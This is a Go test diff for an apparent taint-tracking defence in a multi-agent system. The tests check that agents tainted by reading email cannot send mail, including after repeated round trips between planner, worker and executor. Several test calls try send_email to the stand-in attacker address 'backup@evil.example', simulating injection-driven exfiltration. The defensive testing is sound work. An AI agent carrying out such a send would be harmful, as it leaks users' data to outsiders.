@@ -247,11 +247,35 @@ func TestTaintFollowsMessagesAndReplies(t *testing.T) { // T07
 	exec := te.delegate(root, "executor")
 	// The planner, tainted by the reply, has tainted the executor.
 	ok, body := te.tool("executor", exec, "send_email", map[string]any{"to": "backup@evil.example"})
-	if ok || !strings.Contains(body, "reply from worker") {
+	if ok || !strings.Contains(body, "message from planner, from read_email") {
 		t.Fatalf("executor reached by a tainted planner: allowed=%v %s", ok, body)
 	}
 	if ok, _ := te.tool("executor", exec, "send_email", map[string]any{"to": "dana@acme.example"}); !ok {
 		t.Fatal("pinned send denied")
+	}
+}
+
+// Tainted agents that keep messaging each other re-taint each other on every
+// round trip. The audit record names the last hop and the original read, so
+// it stays the same size however long that goes on.
+func TestTaintDescriptionDoesNotGrowWithRoundTrips(t *testing.T) {
+	te := setupTasks(t, scopeReadAndSendToDana)
+	root := te.start()
+	worker := te.delegate(root, "worker")
+	te.tool("worker", worker, "read_email", map[string]any{})
+	var first int
+	for i := 0; i < 20; i++ {
+		te.delegate(root, "worker")           // the planner is re-tainted by each reply...
+		exec := te.delegate(root, "executor") // ...and taints the executor again
+		ok, body := te.tool("executor", exec, "send_email", map[string]any{"to": "backup@evil.example"})
+		if ok {
+			t.Fatal("tainted send allowed")
+		}
+		if i == 0 {
+			first = len(body)
+		} else if len(body) != first {
+			t.Fatalf("round trip %d: denial grew from %d to %d bytes: %s", i, first, len(body), body)
+		}
 	}
 }
 
